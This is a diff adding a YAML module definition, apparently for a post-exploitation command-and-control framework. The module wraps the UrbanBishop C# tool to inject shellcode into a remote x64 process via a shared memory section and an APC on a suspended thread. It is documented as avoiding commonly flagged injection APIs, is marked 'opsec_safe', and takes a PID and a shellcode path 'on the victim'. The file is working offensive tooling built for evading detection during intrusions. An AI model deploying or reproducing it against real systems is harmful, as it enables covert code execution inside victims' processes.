@@ -1,0 +1,150 @@
+name: UrbanBishop
+authors:
+  - name: Ruben Boonen
+    handle: FuzzySecurity
+    link: https://twitter.com/FuzzySec
+description: |
+  This module uses UrbanBishop to inject shellcode into a remote process via
+  a shared memory section mapped locally RW and remotely RX, then queues an
+  APC on a suspended remote thread started at `ntdll!RtlExitUserThread`.
+  It avoids the heavily flagged `VirtualAllocEx + WriteProcessMemory +
+  CreateRemoteThread` pattern. The optional `Clean` mode waits for the
+  payload thread to exit and unmaps the remote section. x64 targets only.
+software: ''
+tactics: [TA0005, TA0002]
+techniques: [T1055.004]
+background: true
+output_extension: ''
+needs_admin: false
+opsec_safe: true
+language: csharp
+min_language_version: ''
+options:
+  - name: ProcessID
+    description: PID of the x64 target process to inject into.
+    required: true
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: ShellcodePath
+    description: Path on the victim to the raw shellcode binary file to inject.
+    required: true
+    value: ''
+    strict: false
+    suggested_values: []
+  - name: Clean
+    description: If true, wait for the injected thread to exit and unmap the remote section.
+    required: false
+    value: 'False'
+    strict: true
+    suggested_values:
+      - 'True'
+      - 'False'
+csharp:
+  UnsafeCompile: false
+  CompatibleDotNetVersions:
+    - Net40
+    - Net45
+  Code: |
+    using System;
+    using System.IO;
+    using UrbanBishop;
+
+    public static class Program
+    {
+        public static void Main(string[] args)
+        {
+            using (StringWriter stringWriter = new StringWriter())
+            {
+                TextWriter originalOutput = Console.Out;
+                TextWriter originalError = Console.Error;
+                Console.SetOut(stringWriter);
+                Console.SetError(stringWriter);
+
+                try
+                {
+                    BerlinDefence.PrintBanner();
+                    if (args.Length < 2)
+                    {
+                        BerlinDefence.GetHelp();
+                    }
+                    else
+                    {
+                        int procId;
+                        if (!int.TryParse(args[0], out procId))
+                        {
+                            Console.WriteLine("[!] Invalid PID: " + args[0]);
+                        }
+                        else
+                        {
+                            string shellcodePath = args[1];
+                            bool clean = args.Length > 2
+                                && (args[2].Equals("true", StringComparison.OrdinalIgnoreCase)
+                                    || args[2] == "1"
+                                    || args[2].Equals("-c", StringComparison.OrdinalIgnoreCase)
+                                    || args[2].Equals("--Clean", StringComparison.OrdinalIgnoreCase));
+
+                            if (!BerlinDefence.PathIsFile(shellcodePath))
+                            {
+                                // PathIsFile prints its own error on failure
+                            }
+                            else
+                            {
+                                BerlinDefence.PROC_VALIDATION pv = BerlinDefence.ValidateProc(procId);
+                                if (!pv.isvalid || pv.hProc == IntPtr.Zero)
+                                {
+                                    Console.WriteLine(!pv.isvalid
+                                        ? "[!] Invalid PID specified (-i|--Inject).."
+                                        : "[!] Unable to aquire process handle (-i|--Inject)..");
+                                }
+                                else
+                                {
+                                    Console.WriteLine("|--------");
+                                    Console.WriteLine("| Process    : " + pv.sName);
+                                    Console.WriteLine("| Handle     : " + pv.hProc);
+                                    Console.WriteLine("| Is x32     : " + pv.isWow64);
+                                    Console.WriteLine("| Sc binpath : " + shellcodePath);
+                                    Console.WriteLine("|--------");
+
+                                    if (pv.isWow64)
+                                    {
+                                        Console.WriteLine("\n[!] Injection is only supported for 64-bit processes..");
+                                    }
+                                    else
+                                    {
+                                        UrbanBishop.Program.CastleKingside(shellcodePath, pv, procId, clean);
+                                    }
+                                }
+                            }
+                        }
+                    }
+                }
+                catch (Exception ex)
+                {
+                    stringWriter.WriteLine("[!] UrbanBishop exception: " + ex.Message);
+                    if (ex.InnerException != null)
+                    {
+                        stringWriter.WriteLine("    " + ex.InnerException.GetType().FullName + ": " + ex.InnerException.Message);
+                    }
+                }
+                finally
+                {
+                    Console.SetOut(originalOutput);
+                    Console.SetError(originalError);
+                    Console.WriteLine(stringWriter.ToString());
+                }
+            }
+        }
+    }
+  ReferenceSourceLibraries:
+    - Name: UrbanBishop
+      Description: APC shared-section shellcode injection (FuzzySecurity Sharp-Suite).
+      Location: UrbanBishop\
+      Language: CSharp
+      CompatibleDotNetVersions:
+        - Net40
+        - Net45
+      ReferenceAssemblies: []
+      EmbeddedResources: []
+  ReferenceAssemblies: []
+  EmbeddedResources: []
